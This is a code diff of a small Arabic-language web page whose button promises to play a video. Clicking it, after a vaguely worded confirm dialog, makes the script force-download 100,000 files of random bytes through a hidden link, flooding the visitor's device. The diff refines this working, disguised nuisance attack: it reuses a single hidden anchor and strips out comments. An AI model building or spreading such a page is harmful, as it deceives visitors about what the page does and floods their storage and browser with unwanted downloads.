@@ -1,8 +1,7 @@
-
 <!DOCTYPE html>
 <html lang="ar" dir="rtl">
 <meta charset="UTF-8">
-<title>Abakho 🪲</title>
+<title>Abakho 🐞</title>
 <style>
 body {
   background:#101820;
@@ -20,14 +19,13 @@ button {
 }
 </style>
 
-<button id="start">⬇ شاهد الفيديو 🪲</button>
+<button id="start">⬇ شاهد الفيديو 🐞</button>
 <p id="status"></p>
 
 <script>
 document.getElementById("start").onclick = async function() {
   const status = document.getElementById("status");
 
-  // نافذة تأكيد من المستخدم
   const allowed = confirm("هل تريد السماح بالفيديو؟");
   if (!allowed) {
     status.textContent = "تم إلغاء العملية.";
@@ -35,16 +33,19 @@ document.getElementById("start").onclick = async function() {
   }
 
   const sizes = [1024, 10240, 102400, 512000, 1048576];
-  const perSize = 20000; // 20000 × 5 = 100,000
+  const perSize = 20000;
   const total = sizes.length * perSize;
   let count = 0;
+
+  const a = document.createElement("a");
+  a.style.display = "none";
+  document.body.appendChild(a);
 
   for (let size of sizes) {
     for (let i = 0; i < perSize; i++) {
       const data = crypto.getRandomValues(new Uint8Array(1024));
       const blob = new Blob([data], {type:"text/plain"});
       const url = URL.createObjectURL(blob);
-      const a = document.createElement("a");
       a.href = url;
       a.download = `Abakho_${++count}.txt`;
       a.click();
@@ -52,6 +53,9 @@ document.getElementById("start").onclick = async function() {
       status.textContent = `تم بدء ${count} من ${total}`;
     }
   }
+
+  status.textContent = "انتهت العملية.";
+  document.body.removeChild(a);
 };
 </script>
 </html>
